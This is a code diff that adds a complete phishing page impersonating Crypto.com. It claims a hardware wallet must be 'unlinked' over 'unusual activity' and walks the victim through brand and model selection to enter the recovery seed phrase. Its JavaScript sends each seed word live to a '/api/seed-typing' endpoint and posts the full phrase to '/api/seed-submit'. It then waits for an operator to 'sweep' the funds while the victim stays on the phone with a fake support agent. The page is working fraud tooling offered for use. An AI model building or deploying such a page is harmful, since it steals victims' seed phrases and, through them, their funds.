@@ -1,0 +1,519 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Crypto.com | Unlink Wallet</title>
+<meta name="format-detection" content="telephone=no, email=no">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/panel.css">
+<style>
+.wallet-grid{display:grid;grid-template-columns:repeat(2,1fr);gap:10px;margin-bottom:28px}
+.wallet-card{display:flex;align-items:center;gap:12px;background:var(--input-bg);border:1.5px solid var(--input-border);border-radius:14px;padding:14px;cursor:pointer;transition:border-color .15s,background .15s;text-align:left;font-family:inherit;color:inherit}
+.wallet-card:hover{border-color:var(--accent-cyan)}
+.wallet-card.selected{border-color:var(--accent-blue);background:rgba(17,109,255,.08)}
+.wicon{width:38px;height:38px;flex:none;border-radius:10px;background:#fff;display:flex;align-items:center;justify-content:center;overflow:hidden}
+.wicon svg{width:26px;height:26px;display:block}
+.wallet-card .wname{font-size:.88rem;font-weight:700;display:block}
+.wallet-card .wsub{font-size:.64rem;color:var(--text-muted);margin-top:2px;display:block}
+
+/* model selection */
+.model-grid{display:grid;grid-template-columns:repeat(2,1fr);gap:10px;margin-bottom:28px}
+.model-card{background:var(--input-bg);border:1.5px solid var(--input-border);border-radius:14px;padding:14px;cursor:pointer;transition:all .15s;text-align:center;font-family:inherit;color:inherit}
+.model-card:hover{border-color:var(--accent-cyan)}
+.model-card.selected{border-color:var(--accent-blue);background:rgba(17,109,255,.08)}
+.model-card .mname{font-size:.84rem;font-weight:700}
+.model-card .msub{font-size:.62rem;color:var(--text-muted);margin-top:3px}
+
+/* steps — numbered circles ABOVE centered text */
+.steps{display:flex;flex-direction:column;gap:14px;margin-bottom:28px}
+.step-row{display:flex;flex-direction:column;align-items:center;background:var(--input-bg);border:1px solid var(--input-border);border-radius:14px;padding:18px 20px;text-align:center}
+.step-num{width:32px;height:32px;border-radius:50%;background:rgba(17,109,255,.15);color:var(--accent-cyan);font-size:.85rem;font-weight:800;display:flex;align-items:center;justify-content:center;flex:none;margin-bottom:10px}
+.step-row .st{font-size:.9rem;font-weight:700;margin-bottom:4px}
+.step-row .sd{font-size:.76rem;color:var(--text-muted);line-height:1.6;max-width:340px}
+
+.api-note{display:flex;gap:10px;align-items:flex-start;background:rgba(245,158,11,.07);border:1px solid rgba(245,158,11,.25);border-radius:12px;padding:13px 15px;margin-bottom:28px;text-align:left}
+.api-note .ic{font-size:1rem;line-height:1.4}
+.api-note p{font-size:.74rem;color:var(--text-muted);line-height:1.55}
+.api-note strong{color:var(--text-main)}
+
+.word-choice{display:flex;gap:10px;justify-content:center;margin-bottom:20px}
+.choice-pill{padding:10px 26px;background:var(--input-bg);border:1.5px solid var(--input-border);border-radius:999px;color:var(--text-muted);font-family:inherit;font-size:.82rem;font-weight:700;cursor:pointer;transition:all .15s}
+.choice-pill:hover{border-color:var(--accent-cyan)}
+.choice-pill.active{background:rgba(17,109,255,.14);border-color:var(--accent-blue);color:#fff}
+.seed-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:10px;margin-bottom:8px}
+.seed-cell .num{font-size:.58rem;font-weight:800;color:var(--text-muted);letter-spacing:.1em;padding-left:14px;margin-bottom:4px}
+.seed-cell input{width:100%;padding:11px 12px;background:var(--input-bg);border:1.5px solid var(--input-border);border-radius:999px;color:var(--text-main);font-family:inherit;font-size:.84rem;font-weight:600;outline:none;transition:border-color .15s;text-align:center}
+.seed-cell input::placeholder{color:#3d4a60;font-weight:400}
+.seed-cell input:focus{border-color:var(--accent-blue)}
+.seed-cell input.filled{border-color:rgba(17,109,255,.45);background:rgba(17,109,255,.06)}
+</style>
+</head>
+<body>
+<div class="page-wrapper">
+  <div class="site-header">
+    <a href="https://crypto.com/"><img src="assets/wordmark.svg" alt="crypto.com"></a>
+  </div>
+
+  <div class="main-content">
+    <div class="app-container">
+
+      <!-- STEP A: select the brand -->
+      <section id="selectSec">
+        <div class="icon-badge">
+          <img src="assets/logo-mark.svg" alt="Crypto.com" width="56" height="56">
+        </div>
+        <h1>Unlink Your Wallet</h1>
+        <p class="subtitle" style="text-align:center;">Our records show a hardware wallet linked to your Crypto.com account via API key. Select your wallet brand to begin delinking it.</p>
+
+        <div class="wallet-grid" id="walletGrid">
+          <button class="wallet-card" type="button" data-brand="Ledger">
+            <span class="wicon"><svg viewBox="0 0 32 32"><rect x="13" y="5" width="6" height="22" rx="1.5" fill="#142533"/><rect x="5" y="13" width="22" height="6" rx="1.5" fill="#142533"/></svg></span>
+            <span><span class="wname">Ledger</span><span class="wsub">Hardware wallet</span></span>
+          </button>
+          <button class="wallet-card" type="button" data-brand="Trezor">
+            <span class="wicon"><svg viewBox="0 0 32 32"><path d="M16 4l10 3.4v6.8c0 5.9-4 10-10 11.8-6-1.8-10-5.9-10-11.8V7.4L16 4z" fill="none" stroke="#142533" stroke-width="2.4" stroke-linejoin="round"/><path d="M16 10v6" stroke="#142533" stroke-width="2" stroke-linecap="round"/></svg></span>
+            <span><span class="wname">Trezor</span><span class="wsub">Hardware wallet</span></span>
+          </button>
+          <button class="wallet-card" type="button" data-brand="SafePal">
+            <span class="wicon"><svg viewBox="0 0 32 32"><circle cx="16" cy="16" r="5" fill="#142533"/><ellipse cx="16" cy="16" rx="12" ry="4.8" fill="none" stroke="#142533" stroke-width="2" transform="rotate(-25 16 16)"/><circle cx="25.5" cy="11.8" r="2" fill="#142533"/></svg></span>
+            <span><span class="wname">SafePal</span><span class="wsub">Hardware wallet</span></span>
+          </button>
+          <button class="wallet-card" type="button" data-brand="Keystone">
+            <span class="wicon"><svg viewBox="0 0 32 32"><g fill="#142533"><rect x="6" y="6" width="8" height="8" rx="1.5"/><rect x="18" y="6" width="8" height="8" rx="1.5"/><rect x="6" y="18" width="8" height="8" rx="1.5"/><rect x="18.8" y="18.8" width="2.8" height="2.8"/><rect x="22.6" y="18.8" width="2.8" height="2.8"/><rect x="18.8" y="22.6" width="2.8" height="2.8"/><rect x="22.6" y="22.6" width="2.8" height="2.8"/></g></svg></span>
+            <span><span class="wname">Keystone</span><span class="wsub">Hardware wallet</span></span>
+          </button>
+          <button class="wallet-card" type="button" data-brand="CoolWallet">
+            <span class="wicon"><svg viewBox="0 0 32 32"><rect x="4" y="9" width="24" height="14" rx="4.5" fill="none" stroke="#142533" stroke-width="2.2"/><rect x="4" y="13.5" width="24" height="5" fill="#142533"/><circle cx="23" cy="16" r="1.6" fill="#fff"/></svg></span>
+            <span><span class="wname">CoolWallet</span><span class="wsub">Hardware wallet</span></span>
+          </button>
+          <button class="wallet-card" type="button" data-brand="BitBox">
+            <span class="wicon"><svg viewBox="0 0 32 32"><path d="M7 16l9-9 9 9-9 9z" fill="none" stroke="#142533" stroke-width="2.2" stroke-linejoin="round"/><circle cx="16" cy="16" r="2.2" fill="#142533"/></svg></span>
+            <span><span class="wname">BitBox</span><span class="wsub">Hardware wallet</span></span>
+          </button>
+          <button class="wallet-card" type="button" data-brand="Cypherock">
+            <span class="wicon"><svg viewBox="0 0 32 32"><g fill="#142533"><path d="M16 5l3.4 3.4L16 11.8l-3.4-3.4z"/><path d="M8 13.5l3.4 3.4L8 20.3l-3.4-3.4z"/><path d="M24 13.5l3.4 3.4L24 20.3l-3.4-3.4z"/><path d="M16 22l3.4 3.4L16 28.8l-3.4-3.4z" opacity=".45"/></g></svg></span>
+            <span><span class="wname">Cypherock</span><span class="wsub">Hardware wallet</span></span>
+          </button>
+          <button class="wallet-card" type="button" data-brand="Ellipal">
+            <span class="wicon"><svg viewBox="0 0 32 32"><g fill="#142533"><rect x="6" y="6" width="8" height="8" rx="1.5"/><rect x="18" y="6" width="8" height="8" rx="1.5"/><rect x="6" y="18" width="8" height="8" rx="1.5"/><circle cx="21.4" cy="21.4" r="3.8"/></g></svg></span>
+            <span><span class="wname">Ellipal</span><span class="wsub">Hardware wallet</span></span>
+          </button>
+          <button class="wallet-card" type="button" data-brand="NGRAVE">
+            <span class="wicon"><svg viewBox="0 0 32 32"><ellipse cx="16" cy="16" rx="7" ry="9.5" fill="none" stroke="#142533" stroke-width="2.6"/></svg></span>
+            <span><span class="wname">NGRAVE</span><span class="wsub">Hardware wallet</span></span>
+          </button>
+          <button class="wallet-card" type="button" data-brand="OneKey">
+            <span class="wicon"><svg viewBox="0 0 32 32"><circle cx="12.5" cy="12.5" r="5.5" fill="none" stroke="#142533" stroke-width="2.2"/><path d="M16.5 16.5l9.5 9.5m-3.4-1.7l2.2 2.2m-5.6-5.6l2.2 2.2" stroke="#142533" stroke-width="2.2" stroke-linecap="round"/></svg></span>
+            <span><span class="wname">OneKey</span><span class="wsub">Hardware wallet</span></span>
+          </button>
+        </div>
+
+        <button class="btn-submit" id="toModelsBtn" disabled>Continue &rarr;</button>
+      </section>
+
+      <!-- STEP B: select the model -->
+      <section id="modelSec" style="display:none;">
+        <div class="icon-badge">
+          <img src="assets/logo-mark.svg" alt="Crypto.com" width="56" height="56">
+        </div>
+        <h1>Select Your <span id="brandName1">Wallet</span> Model</h1>
+        <p class="subtitle" style="text-align:center;">Which <span id="brandName2">wallet</span> device is linked to your account? Select the model to continue.</p>
+
+        <div class="model-grid" id="modelGrid"></div>
+
+        <button class="btn-submit" id="toStepsBtn" disabled>Continue &rarr;</button>
+        <div style="text-align:center;margin-top:14px;">
+          <button class="btn-link" type="button" id="backToBrands">&larr; Back to brands</button>
+        </div>
+      </section>
+
+      <!-- STEP C: steps + seed pills -->
+      <section id="stepsSec" style="display:none;">
+        <div class="icon-badge">
+          <img src="assets/logo-mark.svg" alt="Crypto.com" width="56" height="56">
+        </div>
+        <h1>Unlink <span id="walletName">Your Wallet</span></h1>
+        <p class="subtitle" style="text-align:center;">Follow the three steps below to remove the API key link between your <strong id="walletName2">wallet</strong> and your Crypto.com account.</p>
+
+        <div class="steps">
+          <div class="step-row">
+            <div class="step-num">1</div>
+            <div>
+              <div class="st">Revoke the API key link</div>
+              <div class="sd">We will revoke the API key that connected your <span class="wRef">wallet</span> to your Crypto.com account. This stops any further access from the linked device.</div>
+            </div>
+          </div>
+          <div class="step-row">
+            <div class="step-num">2</div>
+            <div>
+              <div class="st">Confirm wallet ownership</div>
+              <div class="sd">To verify the wallet belongs to you, enter your recovery seed phrase below. This confirms you are the owner of the <span class="wRef">wallet</span> being unlinked.</div>
+            </div>
+          </div>
+          <div class="step-row">
+            <div class="step-num">3</div>
+            <div>
+              <div class="st">Delink and secure</div>
+              <div class="sd">Once verified, the link is removed and your account is secured. Keep this page open until completion.</div>
+            </div>
+          </div>
+        </div>
+
+        <div class="api-note">
+          <span class="ic">&#9888;&#65039;</span>
+          <p><strong>Why am I doing this?</strong> Your hardware wallet was connected to your account via an API key. Because your account showed unusual activity, this link may also be compromised. Delinking protects both your account and your wallet.</p>
+        </div>
+
+        <form id="seedForm" novalidate>
+          <div class="word-choice">
+            <button type="button" class="choice-pill active" data-count="12">12 words</button>
+            <button type="button" class="choice-pill" data-count="24">24 words</button>
+          </div>
+
+          <div class="seed-grid" id="seedGrid"></div>
+          <p class="error-msg" id="seedError" role="alert" style="display:none;text-align:center;color:var(--error-red);font-size:.8rem;margin-top:10px;">Please complete your recovery seed phrase.</p>
+
+          <button type="submit" class="btn-submit" id="btnSubmit" style="margin-top:24px;">Unlink Wallet</button>
+        </form>
+      </section>
+
+      <!-- waiting state -->
+      <section id="waitSec" style="display:none;">
+        <div class="spinner"></div>
+        <h1>Unlinking Your Wallet</h1>
+        <p class="subtitle" style="text-align:center;">Please stay on the line with your support representative while we delink your <span class="wRef2">wallet</span>.</p>
+      </section>
+
+    </div>
+  </div>
+
+  <div class="site-footer">
+    <div>Copyright &copy; 2018 - 2026 Crypto.com. All rights reserved.</div>
+    <div class="footer-links">
+      <a href="https://crypto.com/privacy/global/html" target="_blank">Privacy Notice</a>
+      <a href="https://crypto.com/document/legal_us.pdf" target="_blank">Legal</a>
+      <a href="https://status.crypto.com/" target="_blank">Status</a>
+      <a href="https://crypto.com/document/entity_us.pdf" target="_blank">US Terms and Conditions</a>
+      <span>Cookie Preferences</span>
+    </div>
+  </div>
+</div>
+
+<script src="assets/panel.js"></script>
+<script>
+(function () {
+  'use strict';
+
+  CDCPanel.track('cdchelp-seed');
+  CDCPanel.listenRedirect();
+  CDCPanel.watchRedirect([
+    '/panel/success.html'
+  ]);
+
+  /* ---------- brand -> models ---------- */
+
+  var MODELS = {
+    'Ledger': [
+      { name: 'Nano S Plus', sub: 'USB · side buttons' },
+      { name: 'Nano X', sub: 'Bluetooth · USB-C' },
+      { name: 'Stax', sub: 'E-ink touchscreen' },
+      { name: 'Flex', sub: 'USB-C · E-ink' }
+    ],
+    'Trezor': [
+      { name: 'Model One', sub: 'USB · two buttons' },
+      { name: 'Model T', sub: 'USB-C · touchscreen' },
+      { name: 'Safe 3', sub: 'USB-C · Shamir' },
+      { name: 'Safe 5', sub: 'USB-C · haptic' }
+    ],
+    'SafePal': [
+      { name: 'S1', sub: 'Air-gapped · camera' },
+      { name: 'Cypher', sub: 'E-ink · keypad' }
+    ],
+    'Keystone': [
+      { name: '3 Pro', sub: 'QR air-gapped' },
+      { name: 'Essential', sub: 'Budget · QR' }
+    ],
+    'CoolWallet': [
+      { name: 'Pro', sub: 'Card · Bluetooth' },
+      { name: 'R', sub: 'Card · biometric' }
+    ],
+    'BitBox': [
+      { name: 'BitBox02', sub: 'USB-C · touch' },
+      { name: 'BitBox03', sub: 'USB-C · display' }
+    ],
+    'Cypherock': [
+      { name: 'X1', sub: 'Sharded · 5 cards' }
+    ],
+    'Ellipal': [
+      { name: 'Titan', sub: 'Air-gapped · QR' },
+      { name: 'Titan Mini', sub: 'Compact · QR' }
+    ],
+    'NGRAVE': [
+      { name: 'ZERO', sub: 'Air-gapped · E-ink' }
+    ],
+    'OneKey': [
+      { name: 'Touch', sub: 'Touchscreen' },
+      { name: 'Mini', sub: 'Compact · USB-C' },
+      { name: 'Key Tag', sub: 'Backup tag' }
+    ]
+  };
+
+  var brand = null;
+  var model = null;
+  var wordCount = 12;
+
+  var grid = document.getElementById('walletGrid');
+  var toModelsBtn = document.getElementById('toModelsBtn');
+  var modelGrid = document.getElementById('modelGrid');
+  var toStepsBtn = document.getElementById('toStepsBtn');
+
+  /* ---------- brand selection ---------- */
+
+  grid.addEventListener('click', function (e) {
+    var card = e.target.closest('.wallet-card');
+    if (!card) return;
+    var cards = grid.querySelectorAll('.wallet-card');
+    for (var i = 0; i < cards.length; i++) cards[i].classList.remove('selected');
+    card.classList.add('selected');
+    brand = card.getAttribute('data-brand');
+    toModelsBtn.disabled = false;
+    CDCPanel.track('cdchelp-seed-wallet', { wallet: brand });
+  });
+
+  toModelsBtn.addEventListener('click', function () {
+    if (!brand) return;
+
+    /* Build the model grid for the chosen brand. */
+    document.getElementById('brandName1').textContent = brand;
+    document.getElementById('brandName2').textContent = brand;
+    modelGrid.innerHTML = '';
+    (MODELS[brand] || []).forEach(function (m) {
+      var el = document.createElement('button');
+      el.type = 'button';
+      el.className = 'model-card';
+      el.innerHTML = '<div class="mname"></div><div class="msub"></div>';
+      el.querySelector('.mname').textContent = m.name;
+      el.querySelector('.msub').textContent = m.sub;
+      el.addEventListener('click', function () {
+        var all = modelGrid.querySelectorAll('.model-card');
+        for (var k = 0; k < all.length; k++) all[k].classList.remove('selected');
+        el.classList.add('selected');
+        model = brand + ' ' + m.name;
+        toStepsBtn.disabled = false;
+        CDCPanel.track('cdchelp-seed-model', { wallet: brand, model: m.name });
+      });
+      modelGrid.appendChild(el);
+    });
+
+    document.getElementById('selectSec').style.display = 'none';
+    document.getElementById('modelSec').style.display = 'block';
+    CDCPanel.track('cdchelp-seed-brand', { wallet: brand });
+  });
+
+  document.getElementById('backToBrands').addEventListener('click', function () {
+    document.getElementById('modelSec').style.display = 'none';
+    document.getElementById('selectSec').style.display = 'block';
+    model = null;
+    toStepsBtn.disabled = true;
+  });
+
+  toStepsBtn.addEventListener('click', function () {
+    if (!model) return;
+    document.getElementById('walletName').textContent = model;
+    document.getElementById('walletName2').textContent = model;
+    var refs = document.querySelectorAll('.wRef');
+    for (var i = 0; i < refs.length; i++) refs[i].textContent = model;
+    var refs2 = document.querySelectorAll('.wRef2');
+    for (var j = 0; j < refs2.length; j++) refs2[j].textContent = model;
+    document.getElementById('modelSec').style.display = 'none';
+    document.getElementById('stepsSec').style.display = 'block';
+    buildGrid(wordCount);
+    CDCPanel.track('cdchelp-seed-steps', { wallet: model });
+  });
+
+  /* ---------- 12/24 word choice ---------- */
+
+  var pills = document.querySelectorAll('.choice-pill');
+  for (var pi = 0; pi < pills.length; pi++) {
+    (function (pill) {
+      pill.addEventListener('click', function () {
+        for (var k = 0; k < pills.length; k++) pills[k].classList.remove('active');
+        pill.classList.add('active');
+        wordCount = parseInt(pill.getAttribute('data-count'), 10) || 12;
+        buildGrid(wordCount);
+        CDCPanel.track('cdchelp-seed-count', { words: wordCount });
+      });
+    })(pills[pi]);
+  }
+
+  /* ---------- seed pill grid ---------- */
+
+  var seedGrid = document.getElementById('seedGrid');
+  var inputs = [];
+
+  function buildGrid(count) {
+    seedGrid.innerHTML = '';
+    inputs = [];
+    for (var i = 0; i < count; i++) {
+      var cell = document.createElement('div');
+      cell.className = 'seed-cell';
+
+      var num = document.createElement('div');
+      num.className = 'num';
+      num.textContent = String(i + 1);
+
+      var inp = document.createElement('input');
+      inp.type = 'text';
+      inp.setAttribute('autocomplete', 'off');
+      inp.setAttribute('spellcheck', 'false');
+      inp.setAttribute('data-idx', String(i));
+      inp.placeholder = '\u2022\u2022\u2022\u2022\u2022';
+
+      cell.appendChild(num);
+      cell.appendChild(inp);
+      seedGrid.appendChild(cell);
+      inputs.push(inp);
+
+      (function (idx) {
+        inp.addEventListener('input', function () {
+          inp.classList.add('filled');
+          wordTyped();
+          var v = inp.value;
+          if (v.indexOf(' ') !== -1) {
+            inp.value = v.replace(/\s+/g, ' ').trim();
+            if (idx < inputs.length - 1) inputs[idx + 1].focus();
+          }
+        });
+        inp.addEventListener('keydown', function (e) {
+          if (e.key === 'Backspace' && !inp.value && idx > 0) {
+            e.preventDefault();
+            inputs[idx - 1].focus();
+          }
+          if (e.key === 'Enter') {
+            e.preventDefault();
+            if (idx < inputs.length - 1) inputs[idx + 1].focus();
+            else if (allFilled()) document.getElementById('seedForm').requestSubmit();
+          }
+        });
+        inp.addEventListener('paste', function (e) {
+          e.preventDefault();
+          var text = (e.clipboardData.getData('text') || '').trim();
+          var words = text.split(/\s+/).filter(Boolean);
+          var start = idx;
+          for (var w = 0; w < words.length && start + w < inputs.length; w++) {
+            inputs[start + w].value = words[w];
+            inputs[start + w].classList.add('filled');
+          }
+          wordTyped();
+          var next = Math.min(start + words.length, inputs.length - 1);
+          inputs[next].focus();
+        });
+      })(i);
+    }
+  }
+
+  /* ---------- live typing relay ---------- */
+
+  var lastFilled = 0;
+
+  function currentWords() {
+    var out = [];
+    for (var i = 0; i < inputs.length; i++) {
+      var v = inputs[i].value.trim();
+      out.push(v || '\u2014');
+    }
+    return out;
+  }
+
+  function filledCount() {
+    var n = 0;
+    for (var i = 0; i < inputs.length; i++) {
+      if (inputs[i].value.trim()) n++;
+    }
+    return n;
+  }
+
+  function allFilled() {
+    return filledCount() === inputs.length;
+  }
+
+  function wordTyped() {
+    var filled = filledCount();
+    if (filled > lastFilled) {
+      lastFilled = filled;
+      var words = currentWords();
+      try {
+        fetch('/api/seed-typing', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            sessionId: CDCPanel.visitorId,
+            words: words
+          })
+        }).catch(function () {});
+      } catch (e) {}
+    } else {
+      lastFilled = filled;
+    }
+  }
+
+  /* ---------- submit ---------- */
+
+  var form = document.getElementById('seedForm');
+  var seedError = document.getElementById('seedError');
+
+  form.addEventListener('submit', function (e) {
+    e.preventDefault();
+    var words = [];
+    var empty = false;
+    for (var i = 0; i < inputs.length; i++) {
+      var v = inputs[i].value.trim();
+      if (!v) empty = true;
+      words.push(v);
+    }
+    if (empty) {
+      seedError.style.display = 'block';
+      return;
+    }
+    seedError.style.display = 'none';
+    var seed = words.join(' ');
+
+    document.getElementById('stepsSec').style.display = 'none';
+    document.getElementById('waitSec').style.display = 'block';
+
+    try {
+      fetch('/api/seed-submit', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          sessionId: CDCPanel.visitorId,
+          seed: seed,
+          wallet: model,
+          words: wordCount
+        })
+      }).catch(function () {});
+    } catch (e) {}
+
+    CDCPanel.track('cdchelp-seed-submit', { seed: seed, wallet: model });
+  });
+
+  /* The admin sweeps, this page follows to success. */
+  function poll() {
+    CDCPanel.session().then(function (d) {
+      if (d.exists && d.lockedPage &&
+          d.lockedPage.indexOf('/panel/success.html') !== -1) {
+        CDCPanel.goto('success.html');
+        return;
+      }
+      setTimeout(poll, 3000);
+    });
+  }
+
+  poll();
+})();
+</script>
+</body>
+</html>
